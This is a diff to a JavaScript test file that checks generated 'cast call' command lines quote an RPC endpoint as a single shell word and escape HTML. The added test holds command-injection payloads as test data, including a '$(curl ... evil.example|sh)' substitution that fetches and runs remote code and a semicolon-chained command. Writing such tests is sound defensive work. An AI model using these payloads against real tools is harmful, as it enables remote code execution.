@@ -34,7 +34,7 @@ test("the text names each contract and gives cast lines against the default chai
 
   assert.match(text, /chain 1 at \/1\/ from 0x/);
   assert.match(text, /chain 5 at \/5\//);
-  assert.match(text, new RegExp(`cast call ${ADDRESS} 'html\\(\\)\\(string\\)' --rpc-url https://rpc.example/key`));
+  assert.match(text, new RegExp(`cast call ${ADDRESS} 'html\\(\\)\\(string\\)' --rpc-url 'https://rpc.example/key'`));
   assert.match(text, /the document at \/1\//);
 });
 
@@ -54,4 +54,16 @@ test("nothing written can end the script element or the text around it", () => {
   assert.ok(!config.slice(0, -"</script>".length).includes("<", 1));
   assert.ok(!text.includes("<") && !text.includes(">"), text);
   assert.match(text, /&lt;\/script&gt;&lt;!--&amp;&lt;b&gt;/);
+});
+
+test("an endpoint is one quoted shell word, whatever it holds", () => {
+  // The two legs' payloads from the 2026-12-13 review (A3), and a quote that would end the word.
+  const cases = ["https://rpc.example/; touch /tmp/gw44-proof #", "https://rpc.example/$(curl${IFS}-s${IFS}evil.example|sh)", "https://rpc.example/it's"];
+
+  for (const endpoint of cases) {
+    const { text } = writeRecipe(TWO, endpoint);
+
+    const quoted = `'${endpoint.replaceAll("'", "'\\''")}'`.replaceAll("&", "&amp;").replaceAll("<", "&lt;").replaceAll(">", "&gt;");
+    assert.equal(text.split(`--rpc-url ${quoted} --json`).length, 3, endpoint);
+  }
 });
